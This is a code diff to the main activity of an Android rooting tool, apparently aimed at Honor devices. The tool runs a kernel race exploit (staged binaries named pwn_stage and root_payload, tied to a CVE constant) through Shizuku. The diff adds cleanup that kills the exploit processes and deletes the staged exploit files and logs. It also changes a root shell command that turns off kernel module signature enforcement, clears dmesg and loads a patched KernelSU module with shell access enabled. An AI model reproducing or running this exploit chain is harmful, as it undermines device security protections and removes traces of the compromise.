@@ -54,6 +54,7 @@ public final class MainActivity extends ComponentActivity implements UiActions {
     private static final long CVE_98260_POLL_INTERVAL_MS = 15_000L;
     private static final long CVE_98260_ROOT_TIMEOUT_MS = 5 * 60_000L;
     private RootManagerSpec manager;
+    private volatile boolean uarRaceSucceeded;
     private static final String SHIZUKU_ASSET_SHA256 =
             "6e273ab0e991c4e79bc8b1bbb9b9dd739ccac1a8712a541a214078886b7b790f";
 
@@ -463,6 +464,7 @@ public final class MainActivity extends ComponentActivity implements UiActions {
     }
 
     private void pipeline() {
+        uarRaceSucceeded = false;
         try {
             if (!Shizuku.pingBinder())
                 throw new IllegalStateException("Shizuku 未运行，请先启动服务");
@@ -547,6 +549,7 @@ public final class MainActivity extends ComponentActivity implements UiActions {
             });
             logError("✗ " + t);
         } finally {
+            if (uarRaceSucceeded) cleanupUarResiduals();
             busy = false;
             ui.post(() -> {
                 uiState.setBusy(false);
@@ -862,11 +865,17 @@ public final class MainActivity extends ComponentActivity implements UiActions {
     private void cleanupStagingAfterSuccess() {
         String work = WORK;
         StringBuilder cmd = new StringBuilder(
-                "rm -f /data/local/tmp/exp117 /data/local/tmp/exp125 /data/local/tmp/ko_patch"
+                "pkill -9 -x pwn_stage 2>/dev/null; pkill -9 -x root_payload 2>/dev/null; "
+                        + "rm -f /data/local/tmp/exp117 /data/local/tmp/exp125 /data/local/tmp/ko_patch"
                         + " /data/local/tmp/ko_syms-117.txt /data/local/tmp/ko_syms-125.txt"
                         + " /data/local/tmp/ksu-template-117.ko /data/local/tmp/ksu-template-125.ko"
                         + " /data/local/tmp/ksu-patched.ko /data/local/tmp/ksu-patched-125.ko"
-                        + " /data/local/tmp/ksud /data/local/tmp/root_stage.sh");
+                        + " /data/local/tmp/ksud /data/local/tmp/root_stage.sh"
+                        + " /data/local/tmp/pwn_stage /data/local/tmp/root_payload"
+                        + " /data/local/tmp/root_socket_client /data/local/tmp/pwn_auto.log"
+                        + " /data/local/tmp/SLIDE_FLAG /data/local/tmp/ROOTED_FLAG"
+                        + " /data/local/tmp/hc_ks_live.txt /data/local/tmp/hc_insmod.out"
+                        + " && rm -rf /data/local/tmp/honor-143204");
         if (work != null && work.matches("^/data/local/tmp/honor-run-[0-9a-fA-F]+$")) {
             cmd.append(" && rm -rf '").append(work).append("'");
         }
@@ -887,8 +896,10 @@ public final class MainActivity extends ComponentActivity implements UiActions {
             shell("cp " + WORK + "/root_stage.sh /data/local/tmp/root_stage.sh"
                     + " && chmod 755 /data/local/tmp/root_stage.sh");
             String grant = shell("cd " + WORK + " && ./ksu_grant");
-            if (!grant.contains("grant_root_rc=0") || !grant.contains("ROOT_STAGE_OK"))
+            if (!grant.contains("grant_root_rc=0") || !grant.contains("ROOT_STAGE_OK")) {
+                logImportantLines(grant, "");
                 throw new IllegalStateException(manager.getDisplayName() + " root fd 初始化失败");
+            }
             String rootIdentity = shell("cat " + WORK + "/root_id").trim();
             log("root identity: " + rootIdentity.replace("\n", " | "));
             if (!rootIdentity.contains("uid=0(root)") || !rootIdentity.contains("context=u:r:ksu:s0"))
@@ -1276,6 +1287,16 @@ public final class MainActivity extends ComponentActivity implements UiActions {
         return 6;
     }
 
+    private void cleanupUarResiduals() {
+        String work = WORK;
+        try {
+            execRootSocket("pkill -9 -x pwn_stage 2>/dev/null; "
+                    + "pkill -9 -x root_payload 2>/dev/null; "
+                    + "echo UAR_CLEANED", 5000);
+        } catch (Throwable ignored) {
+        }
+    }
+
     private String execRootSocket(String cmd, int timeoutMs) {
         String helper = WORK + "/root_socket_client";
         try {
@@ -1439,6 +1460,7 @@ public final class MainActivity extends ComponentActivity implements UiActions {
                 logUarProgress(delta);
                 if (all.contains("PWN_SUCCESS")) {
                     success = true;
+                    uarRaceSucceeded = true;
                     break;
                 }
                 if (all.contains("STEP_ALL_FAILED") || all.contains("PWN_FAILED")
@@ -1496,7 +1518,9 @@ public final class MainActivity extends ComponentActivity implements UiActions {
                 + "echo 0 > /proc/sys/kernel/hung_task_panic 2>/dev/null; "
                 + "echo 0 > /sys/module/module/parameters/sig_enforce 2>/dev/null; "
                 + "dmesg -c >/dev/null 2>&1; "
-                + "(setsid insmod " + WORK + "/ksu-uar-patched.ko > /data/local/tmp/hc_insmod.out 2>&1 < /dev/null &); "
+                + "(setsid sh -c 'insmod " + WORK + "/ksu-uar-patched.ko; "
+                + "echo 1 > /sys/module/kernelsu/parameters/allow_shell 2>/dev/null' "
+                + "> /data/local/tmp/hc_insmod.out 2>&1 < /dev/null &); "
                 + "echo INSMOD_STARTED";
         String loadOut = execRootSocket(loadCmd, 30000);
         if (!loadOut.contains("INSMOD_STARTED")) {
